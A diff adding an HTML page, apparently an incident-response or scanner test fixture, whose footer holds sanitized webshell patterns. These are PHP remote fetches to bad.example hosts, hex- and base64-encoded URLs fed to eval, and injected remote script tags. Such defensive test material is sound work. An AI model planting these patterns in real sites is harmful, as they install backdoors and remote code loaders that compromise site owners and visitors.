@@ -1,0 +1,28 @@
+<!DOCTYPE html>
+<html><head><title>PHP remote IO IR sample</title></head>
+<body>
+<footer class="wp-footer">
+<?php
+// sanitized webshell leftovers
+$fp = fopen("https://php-fopen.bad.example/p.php", "r");
+readfile("https://php-readfile.bad.example/r.txt");
+$lines = file("https://php-file.bad.example/list.txt");
+$sock = fsockopen("php-fsock.bad.example", 80);
+$ch = curl_init();
+curl_setopt($ch, CURLOPT_URL, "https://php-curlopt.bad.example/c");
+// hex encoded https://php-hex.bad.example/h
+echo hex2bin("68747470733a2f2f7068702d6865782e6261642e6578616d706c652f68");
+// pack H* https://php-pack.bad.example/p
+$u = pack("H*", "68747470733a2f2f7068702d7061636b2e6261642e6578616d706c652f70");
+// base64 body is plain URL (partial dump; not real gzip) under gzuncompress cue
+eval(gzuncompress(base64_decode("aHR0cHM6Ly9waHAtZ3p1bmMuYmFkLmV4YW1wbGUvZw==")));
+?>
+<script>
+jQuery.get("https://php-jq.bad.example/j");
+$.ajax({url: "https://php-ajax.bad.example/a", method: "GET"});
+axios.get("https://php-axios.bad.example/x");
+var s = document.createElement("script");
+s.src = "https://php-dynscript.bad.example/s.js";
+</script>
+</footer>
+</body></html>
